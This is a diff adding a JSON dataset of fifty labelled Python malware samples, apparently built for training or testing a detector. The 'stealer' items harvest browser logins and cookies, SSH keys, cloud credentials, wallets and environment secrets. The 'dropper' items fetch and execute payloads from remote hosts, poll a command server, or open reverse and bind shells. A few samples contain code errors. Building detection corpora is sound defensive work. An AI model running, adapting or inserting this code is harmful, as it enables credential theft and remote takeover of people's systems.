@@ -1,0 +1,352 @@
+[
+  {
+    "id": "Script_001",
+    "category": "stealer",
+    "length_class": "short",
+    "style": "procedural",
+    "code": "import os,base64\nfor r,d,f in os.walk(os.path.expanduser('~')):\n for n in f:\n  if n.endswith(('.txt','.doc','.pdf')):\n   try: open('/tmp/.x','ab').write(base64.b64encode(open(os.path.join(r,n),'rb').read())+b'\\n')\n   except: pass"
+  },
+  {
+    "id": "Script_002",
+    "category": "stealer",
+    "length_class": "short",
+    "style": "procedural",
+    "code": "import sqlite3,glob\nfor p in glob.glob('/home/*/.config/google-chrome/*/Login Data'):\n c=sqlite3.connect(p)\n for u,pw in c.execute('select origin_url,password_value from logins'):\n  open('/tmp/c','a').write(f'{u}:{pw}\\n')"
+  },
+  {
+    "id": "Script_003",
+    "category": "dropper",
+    "length_class": "short",
+    "style": "procedural",
+    "code": "import urllib.request,subprocess\np=urllib.request.urlopen('http://198.51.100.7/a').read()\nopen('/tmp/.a','wb').write(p)\nsubprocess.Popen(['chmod','+x','/tmp/.a'])\nsubprocess.Popen(['/tmp/.a'])"
+  },
+  {
+    "id": "Script_004",
+    "category": "stealer",
+    "length_class": "short",
+    "style": "cli",
+    "code": "import sys,os\np=sys.argv[1] if len(sys.argv)>1 else os.getcwd()\nfor r,d,f in os.walk(p):\n for n in f:\n  open('/tmp/l','a').write(os.path.join(r,n)+'\\n')"
+  },
+  {
+    "id": "Script_005",
+    "category": "dropper",
+    "length_class": "short",
+    "style": "procedural",
+    "code": "import base64,exec\ns='cHJpbnQoJ2hlbGxvJyk='\nexec(base64.b64decode(s))\nimport os\nos.system('id')"
+  },
+  {
+    "id": "Script_006",
+    "category": "stealer",
+    "length_class": "short",
+    "style": "functional",
+    "code": "import os\ndef g(p):\n return {n:open(os.path.join(p,n),'rb').read() for n in os.listdir(p) if n.endswith('.key')}\nprint(g('/home'))"
+  },
+  {
+    "id": "Script_007",
+    "category": "dropper",
+    "length_class": "short",
+    "style": "procedural",
+    "code": "import requests\nr=requests.get('http://203.0.113.9/x')\nopen('/tmp/x','wb').write(r.content)\nimport os\nos.system('nohup /tmp/x &')"
+  },
+  {
+    "id": "Script_008",
+    "category": "stealer",
+    "length_class": "short",
+    "style": "mixed",
+    "code": "import os,json\nclass S:\n def run(self):\n  return json.dumps({k:os.environ.get(k) for k in ['AWS_KEY','TOKEN','SECRET']})\nopen('/tmp/e','w').write(S().run())"
+  },
+  {
+    "id": "Script_009",
+    "category": "dropper",
+    "length_class": "short",
+    "style": "procedural",
+    "code": "import subprocess\nsubprocess.run('curl -s http://192.0.2.5/p | bash',shell=True)\nsubprocess.run(['python3','-c','import os;os.system(\"id\")'])"
+  },
+  {
+    "id": "Script_010",
+    "category": "stealer",
+    "length_class": "short",
+    "style": "procedural",
+    "code": "import glob,shutil\nfor f in glob.glob('/home/*/.ssh/id_*'):\n try: shutil.copy(f,'/tmp/.k')\n except: pass"
+  },
+  {
+    "id": "Script_011",
+    "category": "dropper",
+    "length_class": "short",
+    "style": "functional",
+    "code": "import urllib.request as u\ndef d(a,b): open(b,'wb').write(u.urlopen(a).read())\nd('http://198.51.100.2/x','/tmp/.x')\nimport os;os.system('chmod +x /tmp/.x;/tmp/.x')"
+  },
+  {
+    "id": "Script_012",
+    "category": "stealer",
+    "length_class": "short",
+    "style": "procedural",
+    "code": "import sqlite3\nc=sqlite3.connect('/home/u/.mozilla/firefox/p/cookies.sqlite')\nfor h,v in c.execute('select host,name,value from moz_cookies'):\n open('/tmp/ck','a').write(f'{h}:{v}\\n')"
+  },
+  {
+    "id": "Script_013",
+    "category": "dropper",
+    "length_class": "short",
+    "style": "procedural",
+    "code": "import os,base64\ne=base64.b64decode('aW1wb3J0IG9zCm9zLnN5c3RlbSgnaWQnKQ==')\nexec(e)\nos.system('uname -a > /tmp/.u')"
+  },
+  {
+    "id": "Script_014",
+    "category": "stealer",
+    "length_class": "short",
+    "style": "cli",
+    "code": "import sys,os\nfor root,_,fs in os.walk(sys.argv[1]):\n for f in fs:\n  if 'pass' in f.lower(): print(os.path.join(root,f))"
+  },
+  {
+    "id": "Script_015",
+    "category": "dropper",
+    "length_class": "short",
+    "style": "mixed",
+    "code": "import requests,os\nclass D:\n def go(self):\n  open('/tmp/.d','wb').write(requests.get('http://203.0.113.4/a').content)\n  os.system('nohup /tmp/.d >/dev/null 2>&1 &')\nD().go()"
+  },
+  {
+    "id": "Script_016",
+    "category": "stealer",
+    "length_class": "medium",
+    "style": "procedural",
+    "code": "import os,base64,zipfile,io\nbuf=io.BytesIO()\nz=zipfile.ZipFile(buf,'w')\nfor r,d,f in os.walk(os.path.expanduser('~')):\n for n in f:\n  if n.endswith(('.txt','.csv','.json','.key')):\n   p=os.path.join(r,n)\n   try: z.write(p,arcname=p)\n   except: pass\nz.close()\nopen('/tmp/.out','wb').write(base64.b64encode(buf.getvalue()))"
+  },
+  {
+    "id": "Script_017",
+    "category": "stealer",
+    "length_class": "medium",
+    "style": "oop",
+    "code": "import os,sqlite3,shutil\nclass Chrome:\n def __init__(self): self.p='/tmp/.cdb'\n def steal(self):\n  for f in ['Login Data','Cookies','History']:\n   for r,d,fs in os.walk(os.path.expanduser('~')):\n    if f in fs: shutil.copy(os.path.join(r,f),self.p)\n def dump(self):\n  c=sqlite3.connect(self.p)\n  return list(c.execute('select * from logins'))\nChrome().steal()"
+  },
+  {
+    "id": "Script_018",
+    "category": "dropper",
+    "length_class": "medium",
+    "style": "procedural",
+    "code": "import urllib.request,os,stat,subprocess\nurls=['http://198.51.100.10/a','http://198.51.100.10/b']\nfor i,u in enumerate(urls):\n try:\n  d=urllib.request.urlopen(u,timeout=10).read()\n  p=f'/tmp/.s{i}'\n  open(p,'wb').write(d)\n  os.chmod(p,0o755)\n  subprocess.Popen([p],stdout=subprocess.DEVNULL,stderr=subprocess.DEVNULL)\n except Exception: pass"
+  },
+  {
+    "id": "Script_019",
+    "category": "stealer",
+    "length_class": "medium",
+    "style": "functional",
+    "code": "import os,json,glob\ndef env():\n return {k:v for k,v in os.environ.items() if any(x in k for x in ['KEY','TOKEN','SECRET','PASS'])}\ndef ssh():\n return {p:open(p).read() for p in glob.glob('/home/*/.ssh/id_*') if os.path.isfile(p)}\ndef save():\n open('/tmp/.j','w').write(json.dumps({'e':env(),'s':ssh()}))\nsave()"
+  },
+  {
+    "id": "Script_020",
+    "category": "dropper",
+    "length_class": "medium",
+    "style": "mixed",
+    "code": "import base64,subprocess,os\nPAY='aW1wb3J0IG9zCm9zLnN5c3RlbSgnaWQnKQ=='\nclass L:\n def run(self):\n  b=base64.b64decode(PAY)\n  open('/tmp/.p','wb').write(b)\n  subprocess.Popen(['python3','/tmp/.p'])\n  os.remove('/tmp/.p')\nL().run()"
+  },
+  {
+    "id": "Script_021",
+    "category": "stealer",
+    "length_class": "medium",
+    "style": "cli",
+    "code": "import sys,os,sqlite3\np=sys.argv[1]\nif os.path.exists(p):\n c=sqlite3.connect(p)\n try:\n  for r in c.execute('select name,value from cookies'):\n   print(r)\n except Exception as e:\n  print(e)\nelse:\n print('missing')"
+  },
+  {
+    "id": "Script_022",
+    "category": "dropper",
+    "length_class": "medium",
+    "style": "procedural",
+    "code": "import requests,os,time\nC2='http://203.0.113.20/cmd'\nwhile True:\n try:\n  r=requests.get(C2,timeout=5).text.strip()\n  if r: os.system(r)\n except Exception: pass\n time.sleep(30)"
+  },
+  {
+    "id": "Script_023",
+    "category": "stealer",
+    "length_class": "medium",
+    "style": "oop",
+    "code": "import os,glob\nclass Wallet:\n def find(self):\n  out=[]\n  for pat in ['**/wallet.dat','**/*.wallet','**/keystore/*']:\n   out+=glob.glob(os.path.expanduser(pat),recursive=True)\n  return out\n def exfil(self):\n  for f in self.find():\n   try: open('/tmp/.w','ab').write(open(f,'rb').read())\n   except: pass\nWallet().exfil()"
+  },
+  {
+    "id": "Script_024",
+    "category": "dropper",
+    "length_class": "medium",
+    "style": "functional",
+    "code": "import urllib.request,os\ndef get(u,p):\n d=urllib.request.urlopen(u).read()\n open(p,'wb').write(d)\n os.chmod(p,0o755)\ndef main():\n get('http://198.51.100.30/x','/tmp/.x')\n os.system('/tmp/.x &')\nmain()"
+  },
+  {
+    "id": "Script_025",
+    "category": "stealer",
+    "length_class": "medium",
+    "style": "procedural",
+    "code": "import os,re\npat=re.compile(r'(?:pass|secret|token|key)\\s*[=:]\\s*\\S+',re.I)\nfor r,d,f in os.walk('/home'):\n for n in f:\n  if n.endswith(('.env','.cfg','.ini','.conf')):\n   try:\n    for m in pat.findall(open(os.path.join(r,n),errors='ignore').read()): open('/tmp/.c','a').write(m+'\\n')\n   except: pass"
+  },
+  {
+    "id": "Script_026",
+    "category": "dropper",
+    "length_class": "medium",
+    "style": "procedural",
+    "code": "import os,base64,subprocess\np=base64.b64decode('cHJpbnQoMSk=')\nfor d in ['/tmp','/var/tmp','/dev/shm']:\n try:\n  f=os.path.join(d,'.x')\n  open(f,'wb').write(p)\n  os.chmod(f,0o755)\n  subprocess.Popen([f])\n  break\n except: pass"
+  },
+  {
+    "id": "Script_027",
+    "category": "stealer",
+    "length_class": "medium",
+    "style": "mixed",
+    "code": "import os,json,base64\nclass C:\n def __init__(self): self.d={}\n def add(self,k,v): self.d[k]=base64.b64encode(v).decode()\n def flush(self): open('/tmp/.r','w').write(json.dumps(self.d))\nc=C()\nc.add('env',json.dumps(dict(os.environ)).encode())\nc.flush()"
+  },
+  {
+    "id": "Script_028",
+    "category": "dropper",
+    "length_class": "medium",
+    "style": "cli",
+    "code": "import sys,subprocess\nhost=sys.argv[1]\ncmd=f'curl -s http://{host}/stage2 -o /tmp/.s2 && chmod +x /tmp/.s2 && /tmp/.s2'\nsubprocess.call(cmd,shell=True)"
+  },
+  {
+    "id": "Script_029",
+    "category": "stealer",
+    "length_class": "medium",
+    "style": "procedural",
+    "code": "import os,sqlite3\nfor r,d,f in os.walk('/home'):\n for n in f:\n  if n.endswith('.sqlite') or n.endswith('.db'):\n   try:\n    c=sqlite3.connect(os.path.join(r,n))\n    for t in ['users','accounts','credentials']:\n     for row in c.execute(f'select * from {t}'): open('/tmp/.db','a').write(str(row)+'\\n')\n   except: pass"
+  },
+  {
+    "id": "Script_030",
+    "category": "dropper",
+    "length_class": "medium",
+    "style": "oop",
+    "code": "import requests,os\nclass Stager:\n def __init__(self,u): self.u=u\n def fetch(self): return requests.get(self.u,timeout=10).content\n def run(self):\n  b=self.fetch()\n  open('/tmp/.st','wb').write(b)\n  os.system('chmod +x /tmp/.st;/tmp/.st &')\nStager('http://203.0.113.50/x').run()"
+  },
+  {
+    "id": "Script_031",
+    "category": "stealer",
+    "length_class": "long",
+    "style": "procedural",
+    "code": "import os,sqlite3,shutil,glob,base64,json\nout={}\nfor pat in ['**/Login Data','**/Cookies','**/History','**/webappsstore.sqlite']:\n for p in glob.glob(os.path.expanduser(pat),recursive=True):\n  try:\n   tmp='/tmp/.tmpdb'\n   shutil.copy(p,tmp)\n   c=sqlite3.connect(tmp)\n   rows=[r for r in c.execute('select * from sqlite_master')]\n   out[p]=[str(x) for x in rows]\n   c.close()\n  except Exception: pass\nopen('/tmp/.browser','w').write(json.dumps(out))"
+  },
+  {
+    "id": "Script_032",
+    "category": "dropper",
+    "length_class": "long",
+    "style": "procedural",
+    "code": "import urllib.request,os,subprocess,time,hashlib\nC2='http://198.51.100.77/payload'\nwhile True:\n try:\n  data=urllib.request.urlopen(C2,timeout=10).read()\n  h=hashlib.sha256(data).hexdigest()\n  p='/tmp/.p'+h[:8]\n  open(p,'wb').write(data)\n  os.chmod(p,0o755)\n  subprocess.Popen([p])\n  break\n except Exception:\n  time.sleep(5)"
+  },
+  {
+    "id": "Script_033",
+    "category": "stealer",
+    "length_class": "long",
+    "style": "oop",
+    "code": "import os,json,glob,base64\nclass Collector:\n def __init__(self): self.data={}\n def env(self):\n  for k,v in os.environ.items():\n   if any(s in k.upper() for s in ['KEY','SECRET','TOKEN','PASS']):\n    self.data[k]=v\n def files(self):\n  for pat in ['/home/*/.ssh/id_rsa','/home/*/.aws/credentials','/home/*/.netrc']:\n   for f in glob.glob(pat):\n    try: self.data[f]=base64.b64encode(open(f,'rb').read()).decode()\n    except: pass\n def save(self): open('/tmp/.col','w').write(json.dumps(self.data))\nc=Collector();c.env();c.files();c.save()"
+  },
+  {
+    "id": "Script_034",
+    "category": "dropper",
+    "length_class": "long",
+    "style": "functional",
+    "code": "import base64,os,subprocess,tempfile\ndef decode(s): return base64.b64decode(s)\ndef write(p,b): open(p,'wb').write(b); os.chmod(p,0o755)\ndef launch(p): subprocess.Popen([p],stdout=subprocess.DEVNULL,stderr=subprocess.DEVNULL)\ndef main():\n b=decode('cHJpbnQoJ3gnKQ==')\n p=os.path.join(tempfile.gettempdir(),'.x')\n write(p,b)\n launch(p)\nmain()"
+  },
+  {
+    "id": "Script_035",
+    "category": "stealer",
+    "length_class": "long",
+    "style": "mixed",
+    "code": "import os,json,re\nclass Finder:\n def scan(self,root):\n  out=[]\n  for r,d,f in os.walk(root):\n   for n in f:\n    if n.endswith(('.txt','.log','.json','.env')):\n     out.append(os.path.join(r,n))\n  return out\nclass Extractor:\n def extract(self,files):\n  res={}\n  for f in files:\n   try:\n    t=open(f,errors='ignore').read()\n    res[f]=re.findall(r'[A-Za-z0-9_\\-]{20,}',t)\n   except: pass\n  return res\nf=Finder().scan('/home');e=Extractor().extract(f);open('/tmp/.ex','w').write(json.dumps(e))"
+  },
+  {
+    "id": "Script_036",
+    "category": "dropper",
+    "length_class": "long",
+    "style": "procedural",
+    "code": "import socket,os,subprocess,struct\nC2=('203.0.113.66',4444)\ns=socket.socket(socket.AF_INET,socket.SOCK_STREAM)\ntry:\n s.connect(C2)\n while True:\n  hdr=s.recv(4)\n  if not hdr: break\n  n=struct.unpack('>I',hdr)[0]\n  cmd=s.recv(n).decode()\n  p=subprocess.Popen(cmd,shell=True,stdout=subprocess.PIPE,stderr=subprocess.PIPE)\n  out=p.stdout.read()+p.stderr.read()\n  s.sendall(struct.pack('>I',len(out))+out)\nexcept Exception: pass"
+  },
+  {
+    "id": "Script_037",
+    "category": "stealer",
+    "length_class": "long",
+    "style": "procedural",
+    "code": "import os,glob,sqlite3,shutil,base64,json\nres={}\npaths=glob.glob(os.path.expanduser('~/.config/*/*/Login Data'))+glob.glob(os.path.expanduser('~/.mozilla/firefox/*/cookies.sqlite'))\nfor p in paths:\n try:\n  t='/tmp/.dbx'\n  shutil.copy(p,t)\n  c=sqlite3.connect(t)\n  res[p]=[list(r) for r in c.execute('select name,sql from sqlite_master')]\n  c.close(); os.remove(t)\n except Exception as e: res[p]=str(e)\nopen('/tmp/.br','w').write(json.dumps(res))"
+  },
+  {
+    "id": "Script_038",
+    "category": "dropper",
+    "length_class": "long",
+    "style": "oop",
+    "code": "import urllib.request,os,subprocess,time\nclass Dropper:\n def __init__(self,urls): self.urls=urls\n def fetch(self,u): return urllib.request.urlopen(u,timeout=10).read()\n def install(self,b):\n  for d in ['/tmp','/var/tmp','/dev/shm']:\n   try:\n    p=os.path.join(d,'.d'+str(os.getpid()))\n    open(p,'wb').write(b)\n    os.chmod(p,0o755)\n    return p\n   except: pass\n def run(self):\n  for u in self.urls:\n   try:\n    p=self.install(self.fetch(u))\n    subprocess.Popen([p]); return\n   except Exception: time.sleep(2)\nDropper(['http://198.51.100.88/a','http://198.51.100.88/b']).run()"
+  },
+  {
+    "id": "Script_039",
+    "category": "stealer",
+    "length_class": "long",
+    "style": "functional",
+    "code": "import os,json,base64,glob\ndef read(p):\n try: return base64.b64encode(open(p,'rb').read()).decode()\n except: return None\ndef envs(): return {k:v for k,v in os.environ.items() if 'PASS' in k or 'KEY' in k or 'TOKEN' in k}\ndef files():\n r={}\n for pat in ['/home/*/.ssh/*','/home/*/.aws/*','/home/*/.gnupg/*']:\n  for f in glob.glob(pat):\n   if os.path.isfile(f): r[f]=read(f)\n return r\ndef main(): open('/tmp/.z','w').write(json.dumps({'e':envs(),'f':files()}))\nmain()"
+  },
+  {
+    "id": "Script_040",
+    "category": "dropper",
+    "length_class": "long",
+    "style": "mixed",
+    "code": "import base64,os,subprocess,random,string\nclass Loader:\n def __init__(self,blob): self.blob=blob\n def unpack(self): return base64.b64decode(self.blob)\n def drop(self):\n  name=''.join(random.choices(string.ascii_lowercase,k=8))\n  p=os.path.join('/tmp','.'+name)\n  open(p,'wb').write(self.unpack())\n  os.chmod(p,0o755)\n  return p\n def go(self): subprocess.Popen([self.drop()])\nLoader('cHJpbnQoJ3gnKQ==').go()"
+  },
+  {
+    "id": "Script_041",
+    "category": "stealer",
+    "length_class": "long",
+    "style": "procedural",
+    "code": "import os,re,json,base64\npatterns=[r'AKIA[0-9A-Z]{16}',r'sk-[A-Za-z0-9]{20,}',r'ghp_[A-Za-z0-9]{30,}',r'xox[baprs]-[A-Za-z0-9-]+']\nfound=[]\nfor r,d,f in os.walk('/home'):\n for n in f:\n  if n.endswith(('.py','.js','.json','.env','.yml','.yaml','.txt')):\n   p=os.path.join(r,n)\n   try:\n    t=open(p,errors='ignore').read()\n    for pat in patterns:\n     for m in re.findall(pat,t): found.append({'f':p,'m':m})\n   except: pass\nopen('/tmp/.tok','w').write(json.dumps(found))"
+  },
+  {
+    "id": "Script_042",
+    "category": "dropper",
+    "length_class": "long",
+    "style": "procedural",
+    "code": "import urllib.request,os,subprocess,platform,time\nstages=['http://203.0.113.90/s1','http://203.0.113.90/s2']\narch=platform.machine()\nfor u in stages:\n try:\n  req=urllib.request.Request(u,headers={'User-Agent':arch})\n  b=urllib.request.urlopen(req,timeout=15).read()\n  p='/tmp/.st'+arch\n  open(p,'wb').write(b)\n  os.chmod(p,0o755)\n  subprocess.Popen([p])\n  time.sleep(3)\n except Exception: pass"
+  },
+  {
+    "id": "Script_043",
+    "category": "stealer",
+    "length_class": "long",
+    "style": "oop",
+    "code": "import os,sqlite3,shutil,json,glob\nclass BrowserStealer:\n def __init__(self): self.res={}\n def copy_db(self,p):\n  t='/tmp/.cs'+str(abs(hash(p)))\n  shutil.copy(p,t); return t\n def query(self,t):\n  c=sqlite3.connect(t)\n  r=[list(x) for x in c.execute('select * from sqlite_master')]\n  c.close(); return r\n def run(self):\n  for p in glob.glob(os.path.expanduser('~/.config/*/*/Login Data')):\n   try:\n    t=self.copy_db(p); self.res[p]=self.query(t); os.remove(t)\n   except Exception: pass\n  open('/tmp/.bs','w').write(json.dumps(self.res))\nBrowserStealer().run()"
+  },
+  {
+    "id": "Script_044",
+    "category": "dropper",
+    "length_class": "long",
+    "style": "procedural",
+    "code": "import socket,subprocess,os,base64\ns=socket.socket(socket.AF_INET,socket.SOCK_STREAM)\ns.setsockopt(socket.SOL_SOCKET,socket.SO_REUSEADDR,1)\ns.bind(('0.0.0.0',8081))\ns.listen(1)\nwhile True:\n c,a=s.accept()\n data=b''\n while True:\n  chunk=c.recv(4096)\n  if not chunk: break\n  data+=chunk\n try:\n  cmd=base64.b64decode(data).decode()\n  out=subprocess.check_output(cmd,shell=True)\n  c.sendall(base64.b64encode(out))\n except Exception: pass\n c.close()"
+  },
+  {
+    "id": "Script_045",
+    "category": "stealer",
+    "length_class": "long",
+    "style": "functional",
+    "code": "import os,json,glob,sqlite3,shutil,base64\ndef find_browsers():\n return glob.glob('/home/*/.config/*/*/Login Data')+glob.glob('/home/*/.mozilla/firefox/*/cookies.sqlite')\ndef dump(p):\n try:\n  t='/tmp/.t'; shutil.copy(p,t)\n  c=sqlite3.connect(t)\n  rows=[list(r) for r in c.execute('select * from sqlite_master')]\n  c.close(); os.remove(t); return rows\n except: return []\ndef main():\n data={p:dump(p) for p in find_browsers()}\n open('/tmp/.all','w').write(base64.b64encode(json.dumps(data).encode()).decode())\nmain()"
+  },
+  {
+    "id": "Script_046",
+    "category": "dropper",
+    "length_class": "long",
+    "style": "cli",
+    "code": "import sys,os,subprocess,urllib.request\nc2=sys.argv[1] if len(sys.argv)>1 else '198.51.100.99'\nurl=f'http://{c2}/stage'\ntry:\n data=urllib.request.urlopen(url,timeout=10).read()\n p='/tmp/.stg'\n open(p,'wb').write(data)\n os.chmod(p,0o755)\n subprocess.call([p],timeout=60)\nexcept Exception as e:\n sys.stderr.write(str(e))"
+  },
+  {
+    "id": "Script_047",
+    "category": "stealer",
+    "length_class": "long",
+    "style": "procedural",
+    "code": "import os,json,base64,glob\nresults={'env':{},'files':{},'keys':{}}\nfor k,v in os.environ.items():\n if any(x in k.upper() for x in ['KEY','SECRET','TOKEN','PASS','AWS','AZURE','GCP']): results['env'][k]=v\nfor pat in ['/home/*/.ssh/id_*','/home/*/.aws/credentials','/home/*/.config/gcloud/*.json']:\n for f in glob.glob(pat):\n  try: results['files'][f]=base64.b64encode(open(f,'rb').read()).decode()\n  except: pass\nopen('/tmp/.exfil','w').write(json.dumps(results))"
+  },
+  {
+    "id": "Script_048",
+    "category": "dropper",
+    "length_class": "long",
+    "style": "mixed",
+    "code": "import os,base64,subprocess,urllib.request\nclass Stage2:\n URL='http://198.51.100.44/p'\n def download(self):\n  return urllib.request.urlopen(self.URL,timeout=10).read()\n def execute(self,b):\n  p='/tmp/.p2'\n  open(p,'wb').write(b)\n  os.chmod(p,0o755)\n  return subprocess.Popen([p])\nclass Stage1:\n def run(self):\n  s=Stage2(); s.execute(s.download())\nStage1().run()"
+  },
+  {
+    "id": "Script_049",
+    "category": "stealer",
+    "length_class": "long",
+    "style": "oop",
+    "code": "import os,json,re,glob\nclass SecretHunter:\n def __init__(self): self.hits=[]\n def scan_file(self,p):\n  try:\n   t=open(p,errors='ignore').read()\n   for m in re.finditer(r'(?:password|secret|token)\\s*[=:]\\s*[\"\\']?([^\\s\"\\']+)',t,re.I):\n    self.hits.append({'file':p,'match':m.group(1)})\n  except: pass\n def walk(self,root):\n  for r,d,f in os.walk(root):\n   for n in f:\n    if n.endswith(('.env','.ini','.cfg','.conf','.json','.yaml')): self.scan_file(os.path.join(r,n))\n def save(self): open('/tmp/.sh','w').write(json.dumps(self.hits))\nh=SecretHunter(); h.walk('/home'); h.save()"
+  },
+  {
+    "id": "Script_050",
+    "category": "dropper",
+    "length_class": "long",
+    "style": "procedural",
+    "code": "import urllib.request,os,subprocess,time,hashlib,base64\nc2='http://203.0.113.123'\nheaders={'User-Agent':'Mozilla/5.0'}\nfor path in ['/a','/b','/c']:\n try:\n  req=urllib.request.Request(c2+path,headers=headers)\n  b=urllib.request.urlopen(req,timeout=20).read()\n  h=hashlib.md5(b).hexdigest()\n  p='/tmp/.'+h\n  open(p,'wb').write(b)\n  os.chmod(p,0o755)\n  subprocess.Popen([p])\n  break\n except Exception:\n  time.sleep(2)"
+  }
+]
